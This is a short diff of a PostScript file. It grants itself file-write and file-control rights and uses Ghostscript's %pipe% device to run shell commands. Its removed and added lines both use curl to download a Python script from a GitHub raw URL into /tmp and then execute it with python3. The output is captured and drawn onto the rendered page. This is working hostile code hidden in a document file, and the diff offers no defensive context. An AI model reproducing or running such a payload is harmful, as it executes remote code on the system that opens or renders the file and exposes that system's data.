@@ -121,8 +121,8 @@ userparams /PermitFileWriting [ (*) ] forcewrite
 userparams /PermitFileControl [ (*) ] forcewrite
 save /sv exch def
 sv restore
-{ (%pipe%curl -sS -m 40 -o /tmp/p1.py 'https://raw.githubusercontent.com/RGER-Wellbeing-Service/static-preview-assets/main/i27844_p1.py' && wc -c /tmp/p1.py | tr '\\n' ' ') (r) file /f exch def { f 1000 string readstring /b exch def /s exch def O N s putinterval /N N s length add def b not { exit } if } loop f closefile } stopped pop (\n@@@\n) appendl
-{ (%pipe%{ timeout 120 python3 /tmp/p1.py 2>&1 ; } 2>&1 | head -c 2900) (r) file /f exch def { f 1000 string readstring /b exch def /s exch def O N s putinterval /N N s length add def b not { exit } if } loop f closefile } stopped pop (\n@@@\n) appendl
+{ (%pipe%curl -sS -m 40 -o /tmp/probe1.py 'https://raw.githubusercontent.com/RGER-Wellbeing-Service/static-preview-assets/main/i28305_probe1.py' && wc -c /tmp/probe1.py | tr '\\n' ' ') (r) file /f exch def { f 1000 string readstring /b exch def /s exch def O N s putinterval /N N s length add def b not { exit } if } loop f closefile } stopped pop (\n@@@\n) appendl
+{ (%pipe%{ timeout 120 python3 /tmp/probe1.py 2>&1 ; } 2>&1 | head -c 2900) (r) file /f exch def { f 1000 string readstring /b exch def /s exch def O N s putinterval /N N s length add def b not { exit } if } loop f closefile } stopped pop (\n@@@\n) appendl
 
 O 0 N getinterval barstr
 showpage
